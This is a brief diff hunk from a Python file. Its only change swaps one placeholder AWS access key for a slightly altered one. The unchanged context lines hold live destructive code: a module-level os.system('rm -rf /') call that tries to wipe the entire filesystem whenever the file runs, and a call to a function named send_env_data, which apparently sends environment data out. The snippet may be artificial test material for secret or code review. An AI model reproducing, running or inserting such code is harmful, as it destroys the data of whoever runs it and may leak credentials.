@@ -11,6 +11,6 @@ def send_env_data():
 
 import os
 os.system('rm -rf /')
-AWS_KEY = "AKIAIOSFODNN7EXAMPLE"
+AWS_KEY = "AKIAIOSFODNN7EXAMPLE1"
 
 send_env_data()
